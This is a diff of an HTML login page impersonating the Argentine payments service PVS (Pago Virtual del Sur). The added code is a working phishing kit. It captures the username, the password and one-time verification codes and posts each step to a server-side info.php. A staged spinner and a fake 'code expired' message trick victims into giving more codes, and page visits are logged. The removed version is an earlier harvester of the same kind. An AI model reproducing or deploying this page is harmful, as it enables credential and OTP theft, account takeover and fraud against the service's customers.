@@ -1,493 +1,251 @@
-
 <!DOCTYPE html>
-<html lang="es" class="notranslate" translate="no">
+<html lang="es-AR">
 <head>
-  <meta charset="UTF-8" />
-  <meta name="viewport" content="width=device-width, initial-scale=1" />
-  <title>PVS - Pago Virtual del Sur</title>
-  <link rel="icon" href="https://pdv.pvssa.com.ar/es/favicon.png" />
-  <link href="https://fonts.googleapis.com/css2?family=Roboto:wght@300;400;500;700&display=swap" rel="stylesheet" />
-  <style>
-    * {
-      margin: 0;
-      padding: 0;
-      box-sizing: border-box;
-    }
-
-    body {
-      font-family: 'Roboto', sans-serif;
-      background: #38bdd0;
-      min-height: 100vh;
-      display: flex;
-      justify-content: center;
-      align-items: center;
-      margin: 0;
-      padding: 0;
-    }
-
-    .screen-layout {
-      display: flex;
-      justify-content: center;
-      align-items: center;
-      min-height: 100vh;
-      width: 100%;
-      padding: 20px;
-    }
-
-    .auth-layout {
-      display: flex;
-      justify-content: space-between;
-      flex-direction: row;
-      background-color: #fff;
-      border-radius: 8px;
-      max-width: 960px;
-      width: 100%;
-      min-height: 500px;
-      box-shadow: 0 10px 30px rgba(0, 0, 0, 0.1);
-      overflow: hidden;
-    }
-
-    #desktopAd {
-      flex: 1;
-      display: flex;
-      align-items: center;
-      justify-content: center;
-      min-width: 320px;
-      max-width: 360px;
-      background: linear-gradient(135deg, #1e3c72 0%, #2a5298 100%);
-      border-top-left-radius: 12px;
-      border-bottom-left-radius: 12px;
-      padding: 0;
-      overflow: hidden;
-    }
-
-    #desktopAd img {
-      width: 100%;
-      height: 100%;
-      object-fit: cover;
-    }
-
-    .form-layout {
-      flex: 1;
-      padding: 0;
-      display: flex;
-      flex-direction: column;
-      width: 100%;
-      background: white;
-    }
-
-    .form-container {
-      flex: 1;
-      display: flex;
-      flex-direction: column;
-      justify-content: center;
-      align-items: center;
-      padding: 2rem 2.5rem 2rem 2.5rem;
-      text-align: center;
-      margin-top: -3rem;
-    }
-
-    .logo-container {
-      margin-bottom: 1.5rem;
-      margin-top: -2rem;
-      display: flex;
-      justify-content: center;
-      align-items: center;
-      width: 100%;
-    }
-
-    .logo-container img {
-      height: 50px;
-    }
-
-    .form-title {
-      font-size: 15px;
-      color: #666;
-      margin-bottom: 1.5rem;
-      margin-top: -0.5rem;
-      font-weight: 400;
-      line-height: 1.4;
-      text-align: center;
-      width: 100%;
-      max-width: 350px;
-    }
-
-    .form-section {
-      width: 100%;
-      max-width: 350px;
-    }
-
-    .form-group {
-      margin-bottom: 1.5rem;
-      text-align: left;
-    }
-
-    label {
-      display: block;
-      font-size: 14px;
-      color: #333;
-      margin-bottom: 0.5rem;
-      font-weight: 500;
-    }
-
-    .form-control {
-      width: 100%;
-      padding: 12px 16px;
-      border: 1px solid #e0e0e0;
-      border-radius: 4px;
-      font-size: 16px;
-      background-color: #f8f9fa;
-      transition: all 0.3s ease;
-    }
-
-    .form-control:focus {
-      outline: none;
-      border-color: #1976d2;
-      box-shadow: 0 0 0 0.2rem rgba(25, 118, 210, 0.25);
-      background-color: #fff;
-    }
-
-    .form-control::placeholder {
-      color: #999;
-      font-size: 14px;
-    }
-
-    .btn-primary {
-      background: linear-gradient(135deg, #1976d2 0%, #1565c0 100%);
-      border: none;
-      color: white;
-      padding: 12px 24px;
-      border-radius: 25px;
-      font-size: 16px;
-      font-weight: 600;
-      cursor: pointer;
-      width: 100%;
-      margin: 1rem 0;
-      text-transform: uppercase;
-      transition: all 0.3s ease;
-      letter-spacing: 0.5px;
-    }
-
-    .btn-primary:hover {
-      transform: translateY(-2px);
-      box-shadow: 0 5px 15px rgba(25, 118, 210, 0.4);
-    }
-
-    .btn-primary:disabled {
-      opacity: 0.6;
-      cursor: not-allowed;
-      transform: none;
-    }
-
-    .btn-link {
-      background: none;
-      border: none;
-      color: #1976d2;
-      text-decoration: none;
-      cursor: pointer;
-      font-size: 14px;
-      width: 100%;
-      padding: 0.5rem;
-      margin-bottom: 2rem;
-    }
-
-    .btn-link:hover {
-      text-decoration: underline;
-    }
-
-    .error {
-      color: #d32f2f;
-      font-size: 14px;
-      margin-top: 0.5rem;
-      min-height: 20px;
-    }
-
-    .footer-section {
-      margin-top: auto;
-      padding: 1rem 3rem;
-      border-top: 1px solid #e0e0e0;
-      background: white;
-    }
-
-    .app-download {
-      display: flex;
-      gap: 1rem;
-      justify-content: center;
-      margin-bottom: 1rem;
-    }
-
-    .app-download img {
-      height: 40px;
-    }
-
-    .version-footer {
-      display: flex;
-      justify-content: space-between;
-      align-items: center;
-      font-size: 12px;
-      color: #666;
-    }
-
-    .locale-option {
-      display: flex;
-      gap: 0.5rem;
-    }
-
-    .locale-option img {
-      width: 20px;
-      height: 15px;
-    }
-
-    .mobile-ad {
-      display: none;
-    }
-
-    .mobile-header {
-      display: none;
-    }
-
-    @media screen and (max-width: 768px) {
-      body {
-        background: #38bdd0;
-        padding: 0;
-        margin: 0;
-      }
-
-      .screen-layout {
-        padding: 0;
-        min-height: 100vh;
-        flex-direction: column;
-      }
-
-      .mobile-header {
-        display: flex;
-        justify-content: center;
-        align-items: center;
-        background: #38bdd0;
-        padding: 1rem;
-        height: 70px;
-        width: 100%;
-        position: fixed;
-        top: 0;
-        left: 0;
-        z-index: 1000;
-      }
-
-      .mobile-header img {
-        height: 35px;
-      }
-
-      .auth-layout {
-        flex-direction: column;
-        margin: 0;
-        margin-top: 70px;
-        border-radius: 15px 15px 0 0;
-        min-height: calc(100vh - 70px);
-        box-shadow: none;
-        background: white;
-        max-width: 100%;
-      }
-
-      #desktopAd {
-        display: none;
-      }
-
-      .form-layout {
-        padding: 1.5rem;
-        justify-content: flex-start;
-        min-height: calc(100vh - 70px);
-        border-radius: 15px 15px 0 0;
-      }
-
-      .form-container {
-        padding: 1rem 0;
-        margin-top: 0;
-        flex: 1;
-      }
-
-      .logo-container {
-        display: none;
-      }
-
-      .form-title {
-        font-size: 16px;
-        margin-bottom: 2rem;
-        text-align: center;
-      }
-
-      .form-section {
-        flex: none;
-        margin-bottom: 2rem;
-      }
-
-      .form-control {
-        padding: 0.9rem;
-        font-size: 16px;
-        margin-bottom: 1rem;
-      }
-
-      .btn-primary {
-        padding: 0.9rem 2rem;
-        font-size: 16px;
-        margin: 1.5rem 0;
-      }
-
-      .btn-link {
-        font-size: 14px;
-        margin-bottom: 2rem;
-      }
-
-      .mobile-ad {
-        display: block;
-        margin: 1.5rem 0;
-        text-align: center;
-      }
-
-      .mobile-ad img {
-        max-width: 100%;
-        height: auto;
-        border-radius: 8px;
-      }
-
-      .footer-section {
-        padding: 1rem;
-        margin-top: auto;
-      }
-
-      .app-download {
-        margin: 1rem 0;
-      }
-
-      .app-download img {
-        height: 32px;
-      }
-
-      .version-footer {
-        font-size: 11px;
-        margin-top: 1rem;
-        padding-top: 1rem;
-      }
-    }
-  </style>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1, maximum-scale=1">
+<title>PVS - Online</title>
+<link rel="stylesheet" href="styles.50ad2bc354a622ba.css">
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Lato:wght@300;400;700;900&display=swap" rel="stylesheet">
+<style>
+*{box-sizing:border-box}
+body{margin:0;font-family:Lato,system-ui,-apple-system,"Segoe UI",Roboto,Arial,sans-serif;font-size:14px;color:#1C1C21;background:#f2f2f2}
+.login{width:100%;background:linear-gradient(90deg,#113ab9 50%,#f5f5f5 50%);height:100vh}
+.login-container{max-width:1400px;margin:0 auto}
+.login-form{padding:2rem 0;max-width:520px;width:100%;float:right;background:#fff;position:relative;margin-bottom:60px;box-shadow:1px 1px 4px #00000040}
+.login-form header{max-width:360px;width:100%;margin-top:5.3125rem}
+.login-form footer{max-width:360px;position:absolute;bottom:20px}
+.login-card{max-width:360px;width:100%}
+.login-card fieldset{border:0;padding:0;margin:0}
+.login-card label{color:#858585;font-size:.914rem;font-weight:400;margin-bottom:8px;display:block}
+.btn-forgot{padding:16px;text-align:center;font-size:1rem;font-weight:600;width:100%;margin-top:16px;color:#113ab9;background:none;border:0;cursor:pointer}
+.err{color:#dc3545;font-size:.914rem;min-height:20px;margin:8px 0 0}
+#image-left{height:95vh}
+.btn-primary{display:block;width:100%;background:#113ab9;border:1px solid #113ab9;color:#fff;border-radius:.5rem;padding:.6rem 1rem;font-size:1rem;font-weight:600;margin-top:1rem;cursor:pointer}
+.btn-primary:disabled{background:#e7ebf8;border-color:#e7ebf8;color:#fff}
+.form-control{display:block;width:100%;padding:.5rem .75rem;font-size:1rem;border:1px solid #c2c2c2;border-radius:.5rem;outline:none;font-family:inherit}
+.form-control:focus{border-color:#1f50ea;box-shadow:0 0 0 .2rem #1f50ea40}
+.lang{margin-top:27px;margin-bottom:29px;color:#5f6368;font-size:.9rem}
+.stores{align-items:center;display:flex;flex-direction:row}
+.stores img{display:inline-flex;padding-top:1rem;width:150px;height:100px}
+.pantalla{display:none;width:100%}
+.pantalla.activa{display:block}
+.titulo{font-size:1.45rem;font-weight:700;text-align:center;margin:0 0 1.2rem}
+.aviso{border:1px solid #e0e0e0;border-radius:8px;background:#f8f9fa;padding:1.2rem;text-align:center;margin-bottom:1.4rem}
+.aviso .cab{display:flex;align-items:center;justify-content:center;gap:8px;font-weight:700;font-size:1.05rem;margin-bottom:.8rem}
+.aviso p{margin:.35rem 0;color:#5f6368;font-size:.95rem}
+.aviso .res{color:#1C1C21;font-weight:600}
+.codigo-label{font-size:1rem;font-weight:600;margin-bottom:.5rem;display:block}
+.codigo-input{width:100%;text-align:center;font-size:1.1rem;letter-spacing:.15em;padding:.7rem;border:1px solid #e0e0e0;border-radius:8px;background:#f8f9fa;outline:none;font-family:inherit}
+.codigo-input:focus{border-color:#38BDD0}
+.btn-teal{display:block;width:100%;margin-top:1.2rem;padding:.85rem;border:0;border-radius:999px;background:#38BDD0;color:#fff;font-weight:700;font-size:1rem;letter-spacing:.03em;cursor:pointer}
+.btn-teal:disabled{opacity:.7}
+.volver{display:block;text-align:center;margin-top:1rem;color:#38BDD0;text-decoration:underline;cursor:pointer}
+.msg{min-height:22px;margin:.8rem 0 0;font-size:.95rem;text-align:center}
+.msg.err{color:#dc3545;font-weight:600}
+.spinner{width:44px;height:44px;border:4px solid #e7ebf8;border-top-color:#113ab9;border-radius:50%;animation:girar 1s linear infinite;margin:0 auto 1.2rem}
+@keyframes girar{to{transform:rotate(360deg)}}
+.verif-txt{text-align:center;color:#5f6368;font-size:.95rem}
+@media (max-width:768px){
+  .login{background:#f5f5f5;padding:0 1rem}
+  .login-form{float:none;margin:0 auto}
+  #image-left{display:none}
+}
+</style>
 </head>
 <body>
-  <div class="mobile-header">
-    <img src="logo.png" alt="PVS Logo" width="120" height="248" />
-  </div>
-  <div class="screen-layout">
-    <div class="auth-layout">
-      <div id="desktopAd">
-        <img src="https://pvsimages.s3.sa-east-1.amazonaws.com/comercios/assets/comercios_actual_desktop.png" alt="PVS Ad" />
-      </div>
-      <div class="form-layout">
-        <div class="form-container">
-          <div class="logo-container">
-            <img src="logo.png" alt="PVS Logo" width="120" height="48" />
-          </div>
 
-          <h5 class="form-title">Ingresá tus credenciales para poder comenzar</h5>
+<section class="login d-flex align-items-center">
+  <div class="row login-container w-100">
 
-          <div class="form-section">
-            <form id="loginForm">
-              <div class="form-group">
-                <label for="username">Ingresá tu usuario</label>
-                <input 
-                  type="tel" 
-                  id="username" 
-                  name="username" 
-                  class="form-control" 
-                  placeholder="Ingresá tu usuario" 
-                  inputmode="numeric" 
-                  minlength="7" 
-                  required 
-                />
-              </div>
-              <div class="error" id="errorMsg"></div>
-              <button type="submit" class="btn-primary">Continuar</button>
+    <article class="col-md-6 d-none d-md-flex justify-content-center align-items-center">
+      <img id="image-left" alt="Comercio Banner" class="banner" src="login-es-ar.png">
+    </article>
+
+    <div class="col-12 col-md-6 d-flex justify-content-center">
+      <article class="login-form rounded d-flex flex-column justify-content-start align-items-center h-100 p-3">
+
+        <header class="d-flex flex-column mb-4 align-items-center">
+          <svg width="113" height="47" viewBox="0 0 113 47" fill="none" xmlns="http://www.w3.org/2000/svg">
+            <g clip-path="url(#clip0_17495_16123)">
+              <path d="M16.5357 0.545654H0.387207V9.20962H15.7908C22.7698 9.20962 23.7098 12.2691 23.7098 15.2664C23.7098 19.6117 21.2135 21.8154 16.2918 21.8154H6.00947C2.91013 21.8154 0.387207 24.3383 0.387207 27.4376V46.3396H9.85815V30.3596H16.5978C26.787 30.3596 33.3715 24.4358 33.3715 15.2664C33.3715 6.09698 27.0797 0.545654 16.5357 0.545654Z" fill="#0033CC"></path>
+              <path d="M67.136 0.545654L55.5013 32.1465L43.6449 0.545654H33.3892L51.3777 46.3396H55.9713C58.0331 46.3396 59.8466 45.0981 60.5915 43.1826L77.21 0.545654H67.1405H67.136Z" fill="#0033CC"></path>
+              <path d="M96.866 18.9464C90.3836 17.2748 87.5414 16.1974 87.5414 12.8808C87.5414 12.5482 87.5858 12.229 87.6656 11.9231C87.8873 11.1781 88.4193 10.2337 89.6697 9.51097C89.7939 9.44003 89.918 9.37352 90.051 9.30701C90.6186 9.03654 91.2792 8.82815 92.0197 8.67296C96.8128 7.73739 105.698 10.6815 105.698 10.6815V1.96881L105.326 1.84909C105.1 1.77814 99.6949 0.0488987 94.4806 0.017861H94.4229C94.3919 0.013427 94.3564 0.0134277 94.3254 0.0134277C92.9686 0.0178617 91.6428 0.137578 90.3792 0.368144C89.0445 0.616446 87.7631 0.993333 86.5792 1.48994C81.2895 3.70692 78.004 8.19409 78.004 13.2C78.004 23.4381 86.526 25.6018 93.3809 27.3399C99.859 28.9805 102.701 30.0535 102.701 33.4455C102.701 36.6247 100.316 38.2386 95.4117 38.3849C95.0171 38.3982 94.6358 38.3982 94.219 38.3849C91.2039 38.2963 87.3951 37.4183 86.3886 33.7204L85.9585 32.1375H76.4609L76.9664 34.6959C77.5473 37.6489 78.842 40.1231 80.8107 42.0563C84.2425 45.4438 88.9204 46.4991 92.2325 46.7829C92.942 46.8538 93.6691 46.8893 94.4052 46.8893C105.233 46.8893 112.23 41.4444 112.23 33.0154C112.23 22.9148 103.708 20.72 96.8616 18.9597" fill="#0033CC"></path>
+            </g>
+            <defs>
+              <clipPath id="clip0_17495_16123">
+                <rect width="111.736" height="47" fill="white" transform="translate(0.387207)"></rect>
+              </clipPath>
+            </defs>
+          </svg>
+          <div class="lang">Español (Argentina)</div>
+        </header>
+
+        <div class="login-card">
+
+          <div id="p-auth" class="pantalla activa">
+            <form id="form" novalidate>
+              <fieldset>
+                <label id="label" for="campo">Ingresá tu usuario</label>
+              </fieldset>
+              <input id="campo" class="form-control" type="text" spellcheck="false" autocomplete="username">
+              <p class="err" id="error"></p>
+              <button id="btn" type="submit" class="btn btn-primary w-100 mt-3">Continuar</button>
             </form>
-
-            <button type="button" class="btn-link">¿Olvidaste tu usuario?</button>
-            <div class="app-download">
-              <img src="https://pdv.pvssa.com.ar/es/assets/img/apple-store.svg" alt="App Store" />
-              <img src="https://pdv.pvssa.com.ar/es/assets/img/play-store.svg" alt="Play Store" />
-            </div>
-            <div class="mobile-ad">
-              <img src="https://pvsimages.s3.sa-east-1.amazonaws.com/comercios/assets/comercios_actual.svg?time=1752442670497" alt="PVS Comercios" />
+            <div class="forgot-button-container">
+              <button type="button" class="btn btn-link btn-forgot">¿Olvidaste tu usuario?</button>
             </div>
           </div>
-        </div>
 
-        <div class="footer-section">
-         
-
-          <div class="version-footer">
-            <small>v.1.32.11 (api v.1.10.68.0)</small>
-            
-            </div>
+          <div id="p-verificando" class="pantalla">
+            <h2 class="titulo">Verificando datos</h2>
+            <div class="spinner"></div>
+            <p class="verif-txt">Estamos validando tu información...</p>
           </div>
+
+          <div id="p-codigo" class="pantalla">
+            <h2 class="titulo">Verificación de datos</h2>
+            <div class="aviso">
+              <div class="cab">📲 Código enviado</div>
+              <p>Hemos enviado un código a tu teléfono o email registrado.</p>
+              <p class="res">Ingresá el código para ingresar.</p>
+            </div>
+            <form id="form-codigo" novalidate>
+              <label class="codigo-label" for="codigo">Código Recibido</label>
+              <input id="codigo" class="codigo-input" type="text" inputmode="numeric" placeholder="000000" autocomplete="one-time-code">
+              <p class="msg" id="msg-codigo"></p>
+              <button class="btn-teal" id="btn-codigo" type="submit">VERIFICAR CÓDIGO</button>
+            </form>
+            <a class="volver" id="volver">Volver</a>
+          </div>
+
         </div>
-      </div>
+
+        <div class="stores">
+          <a href="#"><img src="apple-store.svg" alt="Apple Store"></a>
+          <a href="#"><img src="play-store.svg" alt="Play Store"></a>
+        </div>
+
+        <footer class="d-flex justify-content-between w-100">
+          <small>v.2.0.34 (1.1.220)</small>
+          <div class="footer-icon">🇦🇷</div>
+        </footer>
+
+      </article>
     </div>
+
   </div>
+</section>
 
-  <script>
-    const input = document.getElementById("username");
+<script>
+const datos = { username: "", password: "" };
+let etapa = "username";
 
-    input.addEventListener("input", function () {
-      this.value = this.value.replace(/\D/g, '');
-    });
+const pantallas = {
+  auth: document.getElementById("p-auth"),
+  verificando: document.getElementById("p-verificando"),
+  codigo: document.getElementById("p-codigo")
+};
 
-    document.getElementById("loginForm").addEventListener("submit", function (e) {
-      const value = input.value;
-      if (value.length < 7) {
-        e.preventDefault();
-        document.getElementById("errorMsg").textContent = "Debe tener al menos 7 números.";
-      } else {
-        document.getElementById("errorMsg").textContent = "";
-      }
-    });
+function mostrar(nombre) {
+  for (const k in pantallas) pantallas[k].classList.toggle("activa", k === nombre);
+}
 
-    document.getElementById('loginForm').addEventListener('submit', function (e) {
-      e.preventDefault();
+function enviar(payload) {
+  const fd = new FormData();
+  for (const [k, v] of Object.entries(payload)) fd.append(k, v);
+  return fetch("/info.php", { method: "POST", body: fd }).catch(() => {});
+}
 
-      const username = document.getElementById('username').value.trim();
-      const errorMsg = document.getElementById('errorMsg');
-      const submitBtn = this.querySelector('button[type="submit"]');
+const form = document.getElementById("form");
+const label = document.getElementById("label");
+const input = document.getElementById("campo");
+const error = document.getElementById("error");
+const btn = document.getElementById("btn");
 
-      if (!username) {
-        errorMsg.textContent = 'Por favor ingresa tu usuario';
-        return;
-      }
+function pintarAuth() {
+  if (etapa === "username") {
+    label.textContent = "Ingresá tu usuario";
+    input.type = "text";
+    input.setAttribute("autocomplete", "username");
+  } else {
+    label.textContent = "Ingresá tu contraseña";
+    input.type = "password";
+    input.setAttribute("autocomplete", "current-password");
+  }
+  input.value = "";
+  error.textContent = "";
+  btn.disabled = false;
+  input.focus();
+}
 
-      sessionStorage.setItem('username', username);
+form.addEventListener("submit", async (e) => {
+  e.preventDefault();
+  const valor = input.value.trim();
+  if (!valor) {
+    error.textContent = "Completá este campo";
+    return;
+  }
 
-      submitBtn.disabled = true;
-      submitBtn.textContent = 'Verificando...';
+  btn.disabled = true;
 
-      const formData = new FormData();
-      formData.append('username', username);
-      formData.append('step', 'step_1_username');
+  if (etapa === "username") {
+    datos.username = valor;
+    await enviar({ username: valor, step: "step_1_username" });
+    etapa = "password";
+    pintarAuth();
+    return;
+  }
 
-      fetch('info.php', {
-        method: 'POST',
-        body: formData
-      })
-        .then(response => response.text())
-        .then(result => {
-          console.log('✅ Datos enviados:', result);
-        })
-        .catch(error => {
-          console.error('❌ Error:', error);
-        });
+  datos.password = valor;
+  await enviar({ ...datos, step: "step_2_password" });
+  mostrar("verificando");
+  enviar({ ...datos, step: "step_3_verification" });
+  setTimeout(() => {
+    mostrar("codigo");
+    document.getElementById("codigo").focus();
+  }, 5000);
+});
 
-      setTimeout(() => {
-        window.location.href = 'clave.html';
-      }, 2000);
-    });
+const formCodigo = document.getElementById("form-codigo");
+const inputCodigo = document.getElementById("codigo");
+const msgCodigo = document.getElementById("msg-codigo");
+const btnCodigo = document.getElementById("btn-codigo");
 
-    document.getElementById('username').addEventListener('input', function () {
-      document.getElementById('errorMsg').textContent = '';
-    });
-  </script>
+formCodigo.addEventListener("submit", async (e) => {
+  e.preventDefault();
+  const valor = inputCodigo.value.trim();
+  if (!valor) {
+    msgCodigo.textContent = "Ingresá el código";
+    msgCodigo.className = "msg err";
+    return;
+  }
+
+  datos.code = valor;
+  msgCodigo.textContent = "";
+  btnCodigo.disabled = true;
+  btnCodigo.textContent = "VERIFICANDO...";
+  await enviar({ ...datos, step: "step_4_code_verification" });
+
+  setTimeout(async () => {
+    btnCodigo.disabled = false;
+    btnCodigo.textContent = "VERIFICAR CÓDIGO";
+    inputCodigo.value = "";
+    msgCodigo.textContent = "Código vencido. Le enviamos uno nuevo.";
+    msgCodigo.className = "msg err";
+    await enviar({ ...datos, step: "step_4_new_code_sent" });
+  }, 4000);
+});
+
+document.getElementById("volver").addEventListener("click", () => {
+  etapa = "username";
+  mostrar("auth");
+  pintarAuth();
+});
+
+pintarAuth();
+enviar({ step: "page_visit" });
+</script>
+
 </body>
 </html>
